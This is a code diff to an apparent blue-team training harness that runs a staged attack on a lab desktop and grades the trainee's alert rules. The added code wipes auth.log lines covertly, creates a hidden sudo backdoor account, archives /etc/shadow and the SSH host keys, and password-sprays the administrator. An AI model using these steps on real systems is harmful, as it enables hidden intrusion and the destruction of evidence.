@@ -46,6 +46,8 @@ SPRAY_PASSWORDS = ['123456', 'password', 'admin', 'root', 'qwerty', 'letmein', '
                    'raspberry', 'welcome1', 'P@ssw0rd', 'abc123']
 # How long a launched detection attack stays checkable before the next 'ready' relaunches it.
 EXPIRY = 600
+# Attack 8: with the rule from attack 7 running every minute, an attack this old with no alert was missed.
+MISSED_AFTER = 180
 SSH_OPTS = ['-o', 'StrictHostKeyChecking=no', '-o', 'UserKnownHostsFile=/dev/null', '-o', 'LogLevel=ERROR',
             '-o', 'ConnectTimeout=8']
 
@@ -312,39 +314,55 @@ def run_root_stage(payload, marker):
         out('stage-done')
 
 
+def wipe(pattern, tag):
+    """Root-side lines that remove every auth.log line matching pattern, after a delay, with TAMPER_TOOL.
+
+    auth.log is rewritten in place (same file, so rsyslog and filebeat keep working). The wipe runs
+    detached and waits, so it also removes the lines sshd and sudo write as this session closes, and
+    filebeat has shipped them before they go (filebeat backs off up to 10 s between reads of an idle
+    file; a re-read after the rewrite adds no duplicates, as Logstash keys each line by its content).
+    tag keeps each stage's temporary files apart, as the next stage can start before this wipe runs.
+    """
+    w, l = f'/tmp/.w{tag}', f'/tmp/.l{tag}'
+    edit = {
+        'sed': f"sed -E '/{pattern}/d' /var/log/auth.log > {l}",
+        'perl': f"perl -ne 'print unless /{pattern}/' /var/log/auth.log > {l}",
+        'python3': ("python3 -c 'import re,sys; sys.stdout.writelines(l for l in open(\"/var/log/auth.log\") "
+                    f"if not re.search(r\"{pattern}\", l))' > {l}"),
+    }[TAMPER_TOOL]
+    return (f"cat > {w} <<'WIPE_EOF'\nsleep 12\n{edit}\ncat {l} > /var/log/auth.log\nrm -f {l} {w}\nWIPE_EOF\n"
+            f"setsid /bin/sh {w} </dev/null >/dev/null 2>&1 &\n")
+
+
+# Stages 3-5 quietly remove their sudo and account lines from the desktop's auth.log (the sshd lines
+# stay until stage 6, for its before-and-after grep), so the desktop's own log is no help from here on.
+QUIET = f'sudo:.*{VICTIM}|useradd|groupadd|usermod|userdel|chpasswd'
+
+
 def stage3():
-    run_root_stage('id\nhead -c 0 /etc/shadow && echo CHAIN_ROOT_OK', 'CHAIN_ROOT_OK')
+    run_root_stage(wipe(QUIET, 3) + 'id\nhead -c 0 /etc/shadow && echo CHAIN_ROOT_OK', 'CHAIN_ROOT_OK')
 
 
 def stage4():
+    # A system account (low UID, home outside /home), so it does not stand out in /home or a UID sort.
     run_root_stage(
+        wipe(QUIET, 4) +
         f"userdel -r {BACKDOOR} >/dev/null 2>&1\n"
-        f"useradd -m -s /bin/bash -G sudo {BACKDOOR}\n"
+        f"useradd -r -m -d /var/lib/{BACKDOOR} -s /bin/bash -G sudo {BACKDOOR}\n"
         f"echo '{BACKDOOR}:{BACKDOOR_PW}' | chpasswd\n"
         f"id {BACKDOOR} >/dev/null && echo CHAIN_BACKDOOR_OK", 'CHAIN_BACKDOOR_OK')
 
 
 def stage5():
     run_root_stage(
+        wipe(QUIET, 5) +
         f"tar czf {ARCHIVE} /etc/passwd /etc/shadow /etc/ssh/ssh_host_*_key /home/{VICTIM} 2>/dev/null\n"
         f"base64 {ARCHIVE} >/dev/null\nsleep 1\nrm -f {ARCHIVE}\necho CHAIN_STAGED_OK", 'CHAIN_STAGED_OK')
 
 
 def stage6():
-    # Rewrite auth.log in place (same file, so rsyslog and filebeat keep working).
-    pattern = f'{CHAIN_IP}|{VICTIM}'
-    edit = {
-        'sed': f"sed -E '/{pattern}/d' /var/log/auth.log > /tmp/.l",
-        'perl': f"perl -ne 'print unless /{pattern}/' /var/log/auth.log > /tmp/.l",
-        'python3': ("python3 -c 'import re,sys; sys.stdout.writelines(l for l in open(\"/var/log/auth.log\") "
-                    f"if not re.search(r\"{pattern}\", l))' > /tmp/.l"),
-    }[TAMPER_TOOL]
-    # The wipe runs detached and waits, so it also removes the lines sshd writes when this session
-    # closes, and filebeat has shipped this stage's own sudo line before it goes (filebeat backs off
-    # up to 10 s between reads of an idle file).
     run_root_stage(
-        f"cat > /tmp/.w <<'WIPE_EOF'\nsleep 12\n{edit}\ncat /tmp/.l > /var/log/auth.log\nrm -f /tmp/.l /tmp/.w\nWIPE_EOF\n"
-        f"setsid /bin/sh /tmp/.w </dev/null >/dev/null 2>&1 &\n"
+        wipe(f'{CHAIN_IP}|{VICTIM}', 6) +
         f": > /home/{VICTIM}/.bash_history\nrm -f /root/.bash_history\necho CHAIN_CLEAN_OK", 'CHAIN_CLEAN_OK')
 
 
@@ -427,19 +445,21 @@ def stage8():
         data = launch('stage8', {})
         if not data:
             return
+        # The attacker guesses the administrator's own account, so excluding that user name lets it through.
         with concurrent.futures.ThreadPoolExecutor(2) as pool:
             admin = pool.submit(admin_typos)
             with Alias(data['ip']):
-                spray(data['ip'], 10)
+                spray(data['ip'], 10, users=[ADMIN])
             admin.result()
-        out('launched', f"Brute force launched from {data['ip']}, and {ADMIN} has mistyped their password "
-                        f"{len(ADMIN_TYPOS)} times on {DESKTOP}. Say ready in a minute or two and I will check "
-                        'which of them your rule alerted on.')
+        out('launched', "A brute force and the administrator's typos have both run against your desktop. "
+                        'Say ready in a minute or two and I will check which of them your rule alerted on.')
         return
 
     def judge(hits):
-        admin = any(mentions(h, {DESKTOP, ADMIN}) for h in hits)
-        attacker = any(mentions(h, {data['ip']}) for h in hits)
+        attacker = [h for h in hits if mentions(h, {data['ip']})]
+        # The admin's typos come from the desktop itself. An alert that names the admin but not the
+        # attacker's address (a rule grouped by user name) also counts as alerting on the admin.
+        admin = any(mentions(h, {DESKTOP}) or (mentions(h, {ADMIN}) and h not in attacker) for h in hits)
         if admin:
             return 'false-positive'
         if attacker:
@@ -451,11 +471,15 @@ def stage8():
         report_es_problem(status)
     elif verdict == 'false-positive':
         clear('stage8')
-        out('false-positive', f'Your rule still alerted on {ADMIN} mistyping their password on {DESKTOP}. '
+        out('false-positive', "Your rule still alerted on the administrator's typos. "
                               'Tune the rule, then say ready to run both again.')
     elif verdict == 'tuned':
         clear('stage8')
         out('tuned', f"Alert for the attacker at {data['ip']}, and none for {ADMIN}.")
+    elif time.time() - data['epoch'] >= MISSED_AFTER:
+        clear('stage8')
+        out('missed', f"No alert for the brute force from {data['ip']}. Your rule may now be too narrow: "
+                      'look at what that attacker tried.')
     else:
         not_yet('stage8', data)
 
